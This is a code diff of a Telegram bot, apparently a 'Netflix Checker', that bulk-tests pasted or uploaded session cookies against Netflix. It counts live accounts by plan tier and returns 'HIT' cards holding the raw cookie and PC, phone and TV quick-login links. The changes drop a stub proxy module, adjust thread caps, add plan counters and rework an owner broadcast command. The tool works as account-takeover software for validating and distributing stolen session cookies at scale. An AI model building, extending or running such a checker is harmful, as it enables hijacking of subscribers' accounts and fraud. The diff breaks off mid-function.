@@ -1,4 +1,4 @@
-"""bot.py — Direct-mode Netflix Checker (no proxy, max 30 workers)."""
+"""bot.py — Netflix Checker Bot: direct mode, max 30 threads, broadcast, clean UI."""
 
 import asyncio
 import contextlib
@@ -8,10 +8,8 @@ import logging
 import os
 import re
 import sqlite3
-import sys
 import threading
 import time
-import types
 import zipfile
 from concurrent.futures import ThreadPoolExecutor
 from dataclasses import dataclass, field
@@ -26,7 +24,7 @@ from telegram import (
     Update,
 )
 from telegram.constants import ParseMode
-from telegram.error import BadRequest, Forbidden, RetryAfter, TelegramError
+from telegram.error import BadRequest, RetryAfter, TelegramError
 from telegram.ext import (
     ApplicationBuilder,
     CallbackQueryHandler,
@@ -36,57 +34,7 @@ from telegram.ext import (
     TypeHandler,
     filters,
 )
-
-# ==================== DIRECT MODE STUB FOR PROXY ====================
-# Injects a dummy `proxy` module BEFORE checker is imported, so proxy.py is
-# never executed and zero proxy connections are ever made.
-
-class _DirectProxyPool:
-    def __init__(self):
-        self.initial_total = 0
-        self.killed_count = 0
-
-    @property
-    def has(self):
-        return False
-
-    def __len__(self):
-        return 0
-
-    def get(self):
-        return None
-
-    def clear(self):
-        self.initial_total = 0
-        self.killed_count = 0
-
-    def get_alive_proxies(self):
-        return []
-
-    def get_all_proxies(self):
-        return []
-
-    def mark_failed(self, *args, **kwargs):
-        pass
-
-    def kill(self, *args, **kwargs):
-        pass
-
-    def set_working(self, *args, **kwargs):
-        pass
-
-    def add_working(self, *args, **kwargs):
-        pass
-
-
-_fake_proxy = types.ModuleType("proxy")
-_fake_proxy.ProxyPool = _DirectProxyPool
-_fake_proxy.parse_proxy = lambda p: None
-_fake_proxy.parse_proxies_from_text = lambda t: []
-_fake_proxy.is_proxy_list_text = lambda t: False
-_fake_proxy.check_proxy = lambda p: (False, "disabled", 0.0)
-_fake_proxy.test_proxies_parallel = lambda *a, **k: []
-sys.modules["proxy"] = _fake_proxy
+from telegram.request import HTTPXRequest
 
 from checker import (
     CheckResult,
@@ -121,10 +69,11 @@ DATA_DIR = Path(os.environ.get("DATA_DIR", "./data"))
 DATA_DIR.mkdir(parents=True, exist_ok=True)
 DB_PATH = str(DATA_DIR / "hits.db")
 
-# HARD CAP: 30 workers max (prevents host abuse bans)
-MAX_THREADS = min(30, max(1, int(os.environ.get("MAX_THREADS", "30"))))
-DEFAULT_THREADS = min(15, MAX_THREADS)
-DEFAULT_RETRIES = min(2, max(1, int(os.environ.get("DEFAULT_RETRIES", "2"))))
+# Threads capped at 30 (safe direct mode)
+HARD_MAX_THREADS = 30
+MAX_THREADS = min(int(os.environ.get("MAX_THREADS", "30")), HARD_MAX_THREADS)
+DEFAULT_THREADS = min(int(os.environ.get("DEFAULT_THREADS", "10")), MAX_THREADS)
+DEFAULT_RETRIES = int(os.environ.get("DEFAULT_RETRIES", "1"))
 MAX_COOKIES_PER_JOB = int(os.environ.get("MAX_COOKIES_PER_JOB", "50000"))
 CHECK_TIMEOUT = int(os.environ.get("CHECK_TIMEOUT", "35"))
 
@@ -196,9 +145,7 @@ def get_all_user_ids() -> list[int]:
     with _USER_DB_LOCK:
         try:
             conn = sqlite3.connect(DB_PATH, timeout=15)
-            rows = conn.execute(
-                "SELECT user_id FROM bot_users ORDER BY last_seen DESC"
-            ).fetchall()
+            rows = conn.execute("SELECT user_id FROM bot_users ORDER BY last_seen DESC").fetchall()
             conn.close()
             return [int(r[0]) for r in rows if r and r[0]]
         except Exception as exc:
@@ -260,7 +207,7 @@ REPLY_KEYBOARD = ReplyKeyboardMarkup(
         [MENU_PASSWORD, MENU_HELP],
     ],
     resize_keyboard=True,
-    input_field_placeholder="Paste cookie or send .txt / .json / .zip…",
+    input_field_placeholder="Paste cookie or send .txt/.json/.zip…",
 )
 
 # ==================== STATE ====================
@@ -271,7 +218,6 @@ class State:
         self.jobs = {}
         self.jobs_by_no = {}
         self.last_job = {}
-        self.proxy_pool = _DirectProxyPool()
         self.hits = {}
         self.hit_counter = 0
         self.hit_order = []
@@ -310,7 +256,6 @@ class CheckJob:
     cookies: list
     threads: int
     retries: int
-    proxy_pool: object
     mode: str = "single"
     bulk_file: bool = False
     stop: threading.Event = field(default_factory=threading.Event)
@@ -330,6 +275,12 @@ class CheckJob:
     standard: int = 0
     basic: int = 0
     other: int = 0
+    plan_premium: int = 0
+    plan_standard: int = 0
+    plan_standard_ads: int = 0
+    plan_basic: int = 0
+    plan_mobile: int = 0
+    plan_other: int = 0
     started: float = 0.0
     message_id: int = None
     job_no: int = 0
@@ -337,6 +288,36 @@ class CheckJob:
 
     def __post_init__(self):
         self.total = len(self.cookies)
+
+
+def _bump_tier(job: CheckJob, tier: str):
+    t = (tier or "").upper()
+    if t == "ULTRA_PREMIUM":
+        job.ultra += 1
+    elif t == "PREMIUM":
+        job.premium += 1
+    elif t == "STANDARD":
+        job.standard += 1
+    elif t == "BASIC":
+        job.basic += 1
+    else:
+        job.other += 1
+
+
+def _bump_plan(job: CheckJob, plan: str):
+    p = (plan or "").strip().lower()
+    if p == "premium":
+        job.plan_premium += 1
+    elif p == "standard":
+        job.plan_standard += 1
+    elif p == "standard with ads":
+        job.plan_standard_ads += 1
+    elif p == "basic":
+        job.plan_basic += 1
+    elif p == "mobile":
+        job.plan_mobile += 1
+    else:
+        job.plan_other += 1
 
 
 # ==================== AUTH ====================
@@ -352,7 +333,7 @@ def restricted(func):
             if m:
                 await m.reply_text("💬 Unsupported chat type.")
             return
-        if ALLOWED_USER_IDS and u.id not in ALLOWED_USER_IDS:
+        if ALLOWED_USER_IDS and u.id not in ALLOWED_USER_IDS and u.id != OWNER_ID:
             if m:
                 await m.reply_text(
                     f"🚫 <b>Access denied.</b>\n\nYour ID: <code>{u.id}</code>",
@@ -458,103 +439,70 @@ def progress_text(job: CheckJob) -> str:
     rate_min = (job.checked / elapsed) * 60
     pct = (job.checked / job.total * 100) if job.total else 0
 
-    return "\n".join(
-        [
-            f"⏳ <b>Checking cookies…</b>  <b>{pct:.0f}%</b> ({job.checked}/{job.total})",
-            f"<code>{progress_bar(pct, 20)}</code>",
-            "",
-            f"⚡ <b>{fmt_duration(elapsed)}</b> • <b>{rate_min:.1f} acc/min</b>",
-            "────────────────────",
-            f"✅ Hits: <b>{job.active}</b>   |  ❌ Invalid: <b>{job.invalid}</b>",
-            f"⏸️ Hold: <b>{job.on_hold}</b>    |  ⚠️ Errors: <b>{job.error}</b>",
-            f"🔓 Free: <b>{job.free}</b>    |  🚫 Blocked: <b>{job.blocked}</b>",
-            "────────────────────",
-            f"👥 Workers: <b>{job.threads}</b> / max {MAX_THREADS}  •  🔄 Retries: <b>{job.retries}</b>",
-            "🌐 Mode: <b>direct</b> (proxy disabled)",
-            (
-                f"⚠️ Last: <code>{esc(job.last_error[:90])}</code>"
-                if job.last_error
-                else ""
-            ),
-        ]
-    ).strip()
-
-
-def _plan_breakdown_hits(results) -> dict:
-    counts = {
-        "Premium": 0,
-        "Standard": 0,
-        "Standard Ads": 0,
-        "Basic": 0,
-        "Mobile": 0,
-        "Other": 0,
-    }
-    for r in results:
-        if (getattr(r, "status", "") or "").upper() != "HIT":
-            continue
-        plan = (getattr(r, "plan", "") or "").strip()
-        if plan == "Premium":
-            counts["Premium"] += 1
-        elif plan == "Standard":
-            counts["Standard"] += 1
-        elif plan == "Standard with Ads":
-            counts["Standard Ads"] += 1
-        elif plan == "Basic":
-            counts["Basic"] += 1
-        elif plan == "Mobile":
-            counts["Mobile"] += 1
-        else:
-            counts["Other"] += 1
-    return counts
+    lines = [
+        f"⏳ <b>Checking cookies…</b>  <b>{pct:.0f}%</b> ({job.checked}/{job.total})",
+        f"<code>{progress_bar(pct, 20)}</code>",
+        "",
+        f"⚡ <b>{fmt_duration(elapsed)}</b> • <b>{rate_min:.1f} acc/min</b>",
+        "────────────────────",
+        f"✅ Hits: <b>{job.active}</b>   |  ❌ Invalid: <b>{job.invalid}</b>",
+        f"⏸️ Hold: <b>{job.on_hold}</b>    |  ⚠️ Errors: <b>{job.error}</b>",
+        f"🔓 Free: <b>{job.free}</b>    |  🚫 Blocked: <b>{job.blocked}</b>",
+        "────────────────────",
+        f"👥 Workers: <b>{job.threads}</b>  •  🔄 Retries: <b>{job.retries}</b>",
+        "🌐 Mode: <b>Direct</b>",
+    ]
+    if job.last_error:
+        lines.append(f"⚠️ Last: <code>{esc(job.last_error[:90])}</code>")
+    return "\n".join(lines)
 
 
 def summary_text(job: CheckJob) -> str:
     elapsed = max(time.monotonic() - job.started, 0.001) if job.started else 0.0
     rate_min = (job.checked / elapsed * 60) if elapsed > 0 else 0.0
-    pct = (job.checked / job.total * 100) if job.total else 100
-    stopped = " (Stopped)" if job.stop.is_set() else ""
-
+    premium_total = job.premium + job.ultra
     invalid_total = job.invalid + job.bad + job.error + job.blocked
-    plans = _plan_breakdown_hits(job.results)
-    premium_hits = plans["Premium"]
+
+    last_err = ""
+    if job.last_error:
+        raw = str(job.last_error).strip()
+        if ":" in raw:
+            code, _, msg = raw.partition(":")
+            code = code.strip()
+            msg = msg.strip()
+            last_err = f"{code} ({msg})" if msg else code
+        else:
+            last_err = raw
 
     lines = [
-        f"✅ <b>Done!{stopped}</b>  <b>{pct:.0f}%</b> ({job.checked}/{job.total})",
-        f"<code>{progress_bar(pct, 20)}</code>",
-        "",
         f"⚡ <b>{fmt_duration(elapsed)}</b> • <b>{rate_min:.1f} acc/min</b>",
         "━━━━━━━━━━━━━━━━━━━━",
         "📊 <b>BULK CHECK SUMMARY</b>",
         "",
-        f"✅ Active Hits: <b>{job.active}</b>  (🌟 <b>{premium_hits} Premium</b>)",
+        f"✅ Active Hits: <b>{job.active}</b> (🌟 <b>{premium_total}</b> Premium)",
         f"⏸️ On Hold: <b>{job.on_hold}</b>",
         f"🔒 Free: <b>{job.free}</b>",
         f"❌ Invalid/Expired: <b>{invalid_total}</b>",
         "",
-        "🎬 <b>Plan Breakdown</b>",
-        f"💎 Premium: <b>{plans['Premium']}</b>  |  ✳️ Standard: <b>{plans['Standard']}</b>",
-        f"📢 Standard Ads: <b>{plans['Standard Ads']}</b>  |  ✴️ Basic: <b>{plans['Basic']}</b>",
-        f"📱 Mobile: <b>{plans['Mobile']}</b>  |  🔸 Other: <b>{plans['Other']}</b>",
+        "💎 <b>Tier Breakdown</b>",
+        f"👑 <b>{job.ultra}</b>  |  ⭐ <b>{job.premium}</b>  |  "
+        f"✳️ <b>{job.standard}</b>  |  ✴️ <b>{job.basic}</b>  |  "
+        f"🔸 <b>{job.other}</b>",
     ]
-    if job.last_error:
-        lines.extend(
-            ["", f"⚠️ <b>Last Error:</b> <code>{esc(job.last_error[:150])}</code>"]
-        )
-    lines.extend(
-        [
-            "",
-            "💡 <i>Tip: Direct mode (proxy removed). Keep workers ≤ 30 to reduce 403 blocks.</i>",
-        ]
-    )
+
+    if last_err:
+        lines.extend(["", f"⚠️ Last Error: <code>{esc(last_err[:150])}</code>"])
+
+    if job.stop.is_set():
+        lines.extend(["", "🛑 <i>Stopped by user — counts may be incomplete.</i>"])
+
     return "\n".join(lines)
 
 
 def format_nonhit(r: CheckResult) -> str:
     icon = {
-        "EXPIRED": "🔴",
-        "INVALID": "🔴",
-        "BLOCKED": "🚫",
-        "ERROR": "⚠️",
+        "EXPIRED": "🔴", "INVALID": "🔴",
+        "BLOCKED": "🚫", "ERROR": "⚠️",
     }.get((r.status or "").upper(), "⚪️")
     return (
         f"{icon} <b>{esc(r.status)}</b>\n"
@@ -566,14 +514,17 @@ def format_nonhit(r: CheckResult) -> str:
 
 
 def hit_keyboard(hid: int, r: CheckResult) -> InlineKeyboardMarkup:
+    pc_url = _pc_login_url(r)
+    mob_url = _mob_login_url(r)
+    tv_url = _tv_login_url(r)
     return InlineKeyboardMarkup(
         [
             [
-                InlineKeyboardButton("💻 PC Login", url=_pc_login_url(r)),
-                InlineKeyboardButton("📱 Phone Login", url=_mob_login_url(r)),
+                InlineKeyboardButton("💻 PC Login", url=pc_url),
+                InlineKeyboardButton("📱 Phone Login", url=mob_url),
             ],
             [
-                InlineKeyboardButton("📺 TV Login", url=_tv_login_url(r)),
+                InlineKeyboardButton("📺 TV Login", url=tv_url),
                 InlineKeyboardButton("🔐 PW", callback_data=f"h:pw:{hid}"),
             ],
             [
@@ -606,9 +557,7 @@ def format_hit(r: CheckResult) -> str:
         )
         lines.append(f"💳 Price: <b>{esc(r.price)}</b>{nxt}")
     if r.video_quality not in ("N/A", ""):
-        lines.append(
-            f"📺 Quality: <b>{esc(r.video_quality)}</b> × {esc(r.screens)} screens"
-        )
+        lines.append(f"📺 Quality: <b>{esc(r.video_quality)}</b> × {esc(r.screens)} screens")
     if r.profiles:
         plural = "profile" if r.profiles == 1 else "profiles"
         pnames = ""
@@ -628,27 +577,22 @@ def format_hit(r: CheckResult) -> str:
     if cookie_str:
         c = cookie_str[:1800]
         lines.append("")
-        lines.append(
-            f"🍪 <code>{esc(c)}{'…' if len(cookie_str) > 1800 else ''}</code>"
-        )
+        lines.append(f"🍪 <code>{esc(c)}{'…' if len(cookie_str) > 1800 else ''}</code>")
 
     pc_url = _pc_login_url(r)
     mob_url = _mob_login_url(r)
     tv_url = _tv_login_url(r)
 
-    lines.extend(
-        [
-            "",
-            "🔗 <b>Quick Login</b>",
-            f'💻 PC: <a href="{esc_url(pc_url)}">Open PC Login</a>',
-            f'📱 Phone: <a href="{esc_url(mob_url)}">Open Phone Login</a>',
-            f'📺 TV: <a href="{esc_url(tv_url)}">Open TV Login</a>',
-        ]
-    )
+    lines.extend([
+        "",
+        "🔗 <b>Quick Login</b>",
+        f'💻 PC: <a href="{esc_url(pc_url)}">Open PC Login</a>',
+        f'📱 Phone: <a href="{esc_url(mob_url)}">Open Phone Login</a>',
+        f'📺 TV: <a href="{esc_url(tv_url)}">Open TV Login</a>',
+    ])
+
     return "\n".join(lines)
 
-
-# ==================== FILE EXTRACTION ====================
 
 async def extract_raw_texts(msg) -> list:
     if not msg:
@@ -677,9 +621,7 @@ async def extract_raw_texts(msg) -> list:
                             continue
                         fn = info.filename.lower()
                         if fn.endswith((".txt", ".json", ".csv", ".log")):
-                            texts.append(
-                                z.read(info.filename).decode("utf-8-sig", "ignore")
-                            )
+                            texts.append(z.read(info.filename).decode("utf-8-sig", "ignore"))
             except Exception as exc:
                 log.warning("zip parse failed: %s", exc)
         else:
@@ -709,11 +651,7 @@ def dedupe(items):
     return out
 
 
-# ==================== EXPORT SENDERS ====================
-
-async def send_results_zip(
-    bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""
-):
+async def send_results_zip(bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""):
     pack = [r for r in results if r.status in ("HIT", "ON_HOLD", "FREE")]
     if not pack:
         return False
@@ -726,8 +664,7 @@ async def send_results_zip(
                 chat_id,
                 document=buf,
                 filename=fname,
-                caption=caption
-                or f"📦 <b>{len(pack)}</b> accounts (ZIP + tiers + flags)",
+                caption=caption or f"📦 <b>{len(pack)}</b> accounts (ZIP + tiers + flags)",
                 parse_mode=ParseMode.HTML,
             ),
             timeout=30,
@@ -738,9 +675,7 @@ async def send_results_zip(
         return False
 
 
-async def send_results_txt(
-    bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""
-):
+async def send_results_txt(bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""):
     pack = [r for r in results if r.status in ("HIT", "ON_HOLD", "FREE")]
     if not pack:
         return False
@@ -753,8 +688,7 @@ async def send_results_txt(
                 chat_id,
                 document=buf,
                 filename=fname,
-                caption=caption
-                or f"📄 <b>{len(pack)}</b> accounts (TXT + links)",
+                caption=caption or f"📄 <b>{len(pack)}</b> accounts (TXT + links)",
                 parse_mode=ParseMode.HTML,
             ),
             timeout=30,
@@ -765,9 +699,7 @@ async def send_results_txt(
         return False
 
 
-async def send_cookies_txt(
-    bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""
-):
+async def send_cookies_txt(bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""):
     pack = [r for r in results if r.status in ("HIT", "ON_HOLD", "FREE")]
     if not pack:
         return False
@@ -791,9 +723,7 @@ async def send_cookies_txt(
         return False
 
 
-async def send_links_txt(
-    bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""
-):
+async def send_links_txt(bot, chat_id: int, results: list, job_no: int = 0, caption: str = ""):
     pack = [r for r in results if r.status in ("HIT", "ON_HOLD", "FREE")]
     if not pack:
         return False
@@ -872,7 +802,6 @@ async def _run_job(bot, job: CheckJob):
                     asyncio.to_thread(
                         check_with_retry,
                         cookie,
-                        job.proxy_pool,
                         job.retries,
                         job.stop,
                     ),
@@ -895,24 +824,16 @@ async def _run_job(bot, job: CheckJob):
             job.results.append(result)
             st = (result.status or "ERROR").upper()
 
-            if st in ("HIT", "ON_HOLD", "FREE"):
-                if st == "HIT":
-                    job.active += 1
-                elif st == "ON_HOLD":
-                    job.on_hold += 1
-                else:
-                    job.free += 1
-
-                if result.tier == "ULTRA_PREMIUM":
-                    job.ultra += 1
-                elif result.tier == "PREMIUM":
-                    job.premium += 1
-                elif result.tier == "STANDARD":
-                    job.standard += 1
-                elif result.tier == "BASIC":
-                    job.basic += 1
-                else:
-                    job.other += 1
+            if st == "HIT":
+                job.active += 1
+                _bump_tier(job, result.tier)
+                _bump_plan(job, result.plan)
+                save_hit_db(result, DB_PATH)
+            elif st == "ON_HOLD":
+                job.on_hold += 1
+                save_hit_db(result, DB_PATH)
+            elif st == "FREE":
+                job.free += 1
                 save_hit_db(result, DB_PATH)
             elif st in ("EXPIRED", "INVALID"):
                 job.invalid += 1
@@ -944,11 +865,7 @@ async def _run_job(bot, job: CheckJob):
 
     try:
         if job.mode == "single":
-            r = (
-                job.results[0]
-                if job.results
-                else CheckResult(status="ERROR", msg="No result")
-            )
+            r = job.results[0] if job.results else CheckResult(status="ERROR", msg="No result")
             if r.status in ("HIT", "ON_HOLD", "FREE"):
                 hid = ST.add_hit(r)
                 text = format_hit(r)
@@ -967,8 +884,7 @@ async def _run_job(bot, job: CheckJob):
                 )
             else:
                 await bot.send_message(
-                    job.chat_id,
-                    text,
+                    job.chat_id, text,
                     parse_mode=ParseMode.HTML,
                     disable_web_page_preview=True,
                     reply_markup=kb,
@@ -984,12 +900,8 @@ async def _run_job(bot, job: CheckJob):
                     InlineKeyboardButton("📄 TXT", callback_data=f"res:txt:{job.job_no}"),
                 ],
                 [
-                    InlineKeyboardButton(
-                        "🍪 Cookies TXT", callback_data=f"res:cookies:{job.job_no}"
-                    ),
-                    InlineKeyboardButton(
-                        "🔗 Login Links TXT", callback_data=f"res:links:{job.job_no}"
-                    ),
+                    InlineKeyboardButton("🍪 Cookies TXT", callback_data=f"res:cookies:{job.job_no}"),
+                    InlineKeyboardButton("🔗 Login Links TXT", callback_data=f"res:links:{job.job_no}"),
                 ],
             ]
         )
@@ -1005,7 +917,9 @@ async def _run_job(bot, job: CheckJob):
                 )
         else:
             await bot.send_message(
-                job.chat_id, text, parse_mode=ParseMode.HTML, reply_markup=kb
+                job.chat_id, text,
+                parse_mode=ParseMode.HTML,
+                reply_markup=kb,
             )
 
         if pack:
@@ -1065,9 +979,8 @@ async def launch_job(update, ctx, cookies, mode="single", bulk_file=False):
     job = CheckJob(
         chat_id=chat_id,
         cookies=cookies,
-        threads=min(ST.default_threads, MAX_THREADS),
-        retries=ST.default_retries,
-        proxy_pool=ST.proxy_pool,
+        threads=max(1, min(ST.default_threads, MAX_THREADS)),
+        retries=max(1, min(ST.default_retries, 3)),
         mode=mode,
         bulk_file=bulk_file,
         job_no=job_no,
@@ -1080,9 +993,9 @@ async def launch_job(update, ctx, cookies, mode="single", bulk_file=False):
         "────────────────────\n"
         f"📦 Mode: <b>{mode_label}</b>\n"
         f"🍪 Cookies: <b>{job.total}</b>\n"
-        f"👥 Workers: <b>{job.threads}</b> / max {MAX_THREADS}\n"
+        f"👥 Workers: <b>{job.threads}</b>\n"
         f"🔄 Retries: <b>{job.retries}</b>\n"
-        f"🌐 Network: <b>direct</b>\n"
+        f"🌐 Mode: <b>Direct</b>\n"
         f"⏱ Timeout/item: <b>{CHECK_TIMEOUT}s</b>",
         parse_mode=ParseMode.HTML,
     )
@@ -1090,11 +1003,126 @@ async def launch_job(update, ctx, cookies, mode="single", bulk_file=False):
     asyncio.create_task(_run_job(ctx.bot, job))
 
 
+# ==================== BROADCAST ====================
+
+async def _run_broadcast(ctx, status_msg, source_msg, text):
+    user_ids = get_all_user_ids()
+    total = len(user_ids)
+    sent = 0
+    failed = 0
+
+    for idx, uid in enumerate(user_ids, 1):
+        try:
+            if source_msg is not None:
+                await ctx.bot.copy_message(
+                    chat_id=uid,
+                    from_chat_id=source_msg.chat_id,
+                    message_id=source_msg.message_id,
+                )
+            else:
+                await ctx.bot.send_message(
+                    uid, text,
+                    parse_mode=ParseMode.HTML,
+                    disable_web_page_preview=True,
+                )
+            sent += 1
+        except RetryAfter as e:
+            await asyncio.sleep(float(e.retry_after) + 1)
+            try:
+                if source_msg is not None:
+                    await ctx.bot.copy_message(
+                        chat_id=uid,
+                        from_chat_id=source_msg.chat_id,
+                        message_id=source_msg.message_id,
+                    )
+                else:
+                    await ctx.bot.send_message(
+                        uid, text,
+                        parse_mode=ParseMode.HTML,
+                        disable_web_page_preview=True,
+                    )
+                sent += 1
+            except Exception:
+                failed += 1
+        except TelegramError:
+            failed += 1
+        except Exception:
+            failed += 1
+
+        await asyncio.sleep(0.05)
+        if idx % 25 == 0:
+            with contextlib.suppress(TelegramError):
+                await status_msg.edit_text(
+                    f"📣 Broadcasting… <b>{idx}</b>/{total} (✅ {sent} · ❌ {failed})",
+                    parse_mode=ParseMode.HTML,
+                )
+
+    with contextlib.suppress(TelegramError):
+        await status_msg.edit_text(
+            "✅ <b>Broadcast complete</b>\n"
+            "────────────────────\n"
+            f"📤 Sent: <b>{sent}</b>\n"
+            f"❌ Failed/blocked: <b>{failed}</b>\n"
+            f"👥 Total: <b>{total}</b>",
+            parse_mode=ParseMode.HTML,
+        )
+
+
+async def _start_broadcast(ctx, chat_id, source_msg, text):
+    user_ids = get_all_user_ids()
+    if not user_ids:
+        await ctx.bot.send_message(chat_id, "No tracked users yet.")
+        return
+    status = await ctx.bot.send_message(
+        chat_id,
+        f"📣 Broadcasting to <b>{len(user_ids)}</b> users…",
+        parse_mode=ParseMode.HTML,
+    )
+    try:
+        await _run_broadcast(ctx, status, source_msg, text)
+    except Exception as exc:
+        log.exception("broadcast failed: %s", exc)
+        with contextlib.suppress(TelegramError):
+            await status.edit_text(f"⚠️ Broadcast error: {esc(exc)}", parse_mode=ParseMode.HTML)
+
+
+async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
+    """Owner-only: broadcast text or any message to all tracked users."""
+    u = update.effective_user
+    msg = update.effective_message
+    if not u or not msg:
+        return
+    if u.id != OWNER_ID:
+        await msg.reply_text("🚫 Owner only.")
+        return
+
+    target_msg = msg.reply_to_message
+    text = " ".join(ctx.args).strip() if ctx.args else ""
+
+    if not target_msg and not text:
+        user_ids = get_all_user_ids()
+        if not user_ids:
+            await msg.reply_text("No tracked users yet.")
+            return
+        ST.flows[u.id] = {"type": "broadcast", "step": "await_msg"}
+        await msg.reply_text(
+            "📣 <b>Broadcast Mode</b>\n"
+            "────────────────────\n"
+            "Send the message you want to broadcast to <b>all users</b>.\n"
+            "You can send: text, photo, video, document, voice or sticker.\n\n"
+            "<i>Send /cancel to abort.</i>",
+            parse_mode=ParseMode.HTML,
+        )
+        return
+
+    await _start_broadcast(ctx, msg.chat_id, target_msg, text)
+
+
 # ==================== COMMANDS ====================
 
 def main_menu_text() -> str:
     return (
-        "🍿 <b>Netflix Checker — Direct Mode</b>\n"
+        "🍿 <b>Netflix Checker Bot</b>\n"
         "━━━━━━━━━━━━━━━━━━━━━━━━━━━\n\n"
         "📋 <b>Paste single cookie</b> → sends HIT card in chat\n"
         "📁 <b>Send .txt / .json / .zip</b> → auto ZIP + TXT + tier folders\n"
@@ -1102,7 +1130,7 @@ def main_menu_text() -> str:
         "💬 Or reply with <code>/check</code>\n\n"
         f"⚙️ Workers: <b>{ST.default_threads}</b> / max <b>{MAX_THREADS}</b>  ·  "
         f"Retries: <b>{ST.default_retries}</b>\n"
-        "🌐 Network: <b>direct</b> (no proxy)\n\n"
+        "🌐 Mode: <b>Direct</b>\n\n"
         "👇 <i>Use the menu below</i>"
     )
 
@@ -1175,146 +1203,6 @@ async def cmd_stats(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     )
 
 
-async def _send_broadcast_one(bot, uid: int, text: str, target_msg) -> str:
-    try:
-        if target_msg:
-            await bot.copy_message(
-                chat_id=uid,
-                from_chat_id=target_msg.chat_id,
-                message_id=target_msg.message_id,
-            )
-            return "ok"
-
-        try:
-            await bot.send_message(
-                uid,
-                text,
-                parse_mode=ParseMode.HTML,
-                disable_web_page_preview=True,
-            )
-        except BadRequest as e:
-            err = str(e).lower()
-            if "parse" in err or "entity" in err or "tag" in err:
-                await bot.send_message(
-                    uid,
-                    text,
-                    parse_mode=None,
-                    disable_web_page_preview=True,
-                )
-            else:
-                raise
-        return "ok"
-
-    except RetryAfter as e:
-        await asyncio.sleep(float(e.retry_after) + 1)
-        try:
-            if target_msg:
-                await bot.copy_message(
-                    chat_id=uid,
-                    from_chat_id=target_msg.chat_id,
-                    message_id=target_msg.message_id,
-                )
-            else:
-                await bot.send_message(
-                    uid,
-                    text,
-                    parse_mode=ParseMode.HTML,
-                    disable_web_page_preview=True,
-                )
-            return "ok"
-        except Exception:
-            return "error"
-
-    except Forbidden:
-        return "blocked"
-
-    except TelegramError as e:
-        log.warning("Broadcast to %s failed: %s", uid, e)
-        return "error"
-
-    except Exception as e:
-        log.warning("Broadcast to %s unexpected error: %s", uid, e)
-        return "error"
-
-
-async def cmd_broadcast(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
-    u = update.effective_user
-    msg = update.effective_message
-    if not u or not msg:
-        return
-    if u.id != OWNER_ID:
-        await msg.reply_text("🚫 Owner only.")
-        return
-
-    user_ids = get_all_user_ids()
-    if not user_ids:
-        await msg.reply_text("No tracked users yet.")
-        return
-
-    target_msg = msg.reply_to_message
-
-    text = ""
-    if msg.text:
-        parts = msg.text.split(None, 1)
-        text = parts[1].strip() if len(parts) > 1 else ""
-
-    if not target_msg and not text:
-        await msg.reply_text(
-            "📣 <b>Broadcast</b>\n"
-            "────────────────────\n"
-            "Usage:\n"
-            "• <code>/broadcast &lt;message&gt;</code> — send text\n"
-            "• Reply to any message with <code>/broadcast</code> — copies it\n\n"
-            "<i>Tip: HTML tags work in text mode.</i>",
-            parse_mode=ParseMode.HTML,
-        )
-        return
-
-    total = len(user_ids)
-    status = await msg.reply_text(
-        f"📣 Broadcasting to <b>{total}</b> users…",
-        parse_mode=ParseMode.HTML,
-    )
-
-    sent = failed = blocked = 0
-    started = time.monotonic()
-
-    for idx, uid in enumerate(user_ids, 1):
-        result = await _send_broadcast_one(ctx.bot, uid, text, target_msg)
-        if result == "ok":
-            sent += 1
-        elif result == "blocked":
-            blocked += 1
-        else:
-            failed += 1
-
-        await asyncio.sleep(0.06)
-
-        if idx % 25 == 0 or idx == total:
-            elapsed = max(time.monotonic() - started, 0.001)
-            rate = idx / elapsed
-            eta = (total - idx) / rate if rate > 0 else 0
-            with contextlib.suppress(TelegramError):
-                await status.edit_text(
-                    f"📣 Broadcasting… <b>{idx}</b>/{total}\n"
-                    f"✅ Sent: <b>{sent}</b> · ❌ Failed: <b>{failed}</b>\n"
-                    f"🚫 Blocked: <b>{blocked}</b>\n"
-                    f"⏱ ETA: <b>{fmt_duration(eta)}</b>",
-                    parse_mode=ParseMode.HTML,
-                )
-
-    lines = [
-        "✅ <b>Broadcast complete</b>",
-        "────────────────────",
-        f"📤 Sent: <b>{sent}</b>",
-        f"❌ Failed: <b>{failed}</b>",
-        f"🚫 Blocked bot: <b>{blocked}</b>",
-        f"👥 Total: <b>{total}</b>",
-    ]
-    with contextlib.suppress(TelegramError):
-        await status.edit_text("\n".join(lines), parse_mode=ParseMode.HTML)
-
-
 async def cmd_feedback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
     msg = update.effective_message
     u = update.effective_user
@@ -1333,7 +1221,7 @@ async def cmd_feedback(update: Update, ctx: ContextTypes.DEFAULT_TYPE):
             "💬 <b>Send Feedback to Owner</b>\n"
             "────────────────────\n"
             "Usage:\n"
-            "• <code>/feedback hi owner</code>\n"
+            "• <code>/feedback hi</code>\n"
             "• Reply to a message with <code>/feedback</code>",
             parse_mode=ParseMode.HTML,
         )
@@ -1410,12 +1298,8 @@ async def cmd_status(update, ctx):
                     InlineKeyboardButton("📄 TXT", callback_data=f"res:txt:{job.job_no}"),
                 ],
                 [
-                    InlineKeyboardButton(
-                        "🍪 Cookies TXT", callback_data=f"res:cookies:{job.job_no}"
-                    ),
-                    InlineKeyboardButton(
-                        "🔗 Login Links TXT", callback_data=f"res:links:{job.job_no}"
-                    ),
+                    InlineKeyboardButton("🍪 Cookies TXT", callback_data=f"res:cookies:{job.job_no}"),
+                    InlineKeyboardButton("🔗 Login Links TXT", callback_data=f"res:links:{job.job_no}"),
                 ],
             ]
         )
@@ -1461,7 +1345,7 @@ async def cmd_threads(update, ctx):
     if not ctx.args or not ctx.args[0].isdigit():
         await update.effective_message.reply_text(
             f"👥 <b>Workers</b>: {ST.default_threads} / max {MAX_THREADS}\n"
-            f"Usage: <code>/threads 15</code> (capped at {MAX_THREADS})",
+            f"Usage: <code>/threads 15</code>",
             parse_mode=ParseMode.HTML,
         )
         return
@@ -1477,11 +1361,11 @@ async def cmd_retries(update, ctx):
     if not ctx.args or not ctx.args[0].isdigit():
         await update.effective_message.reply_text(
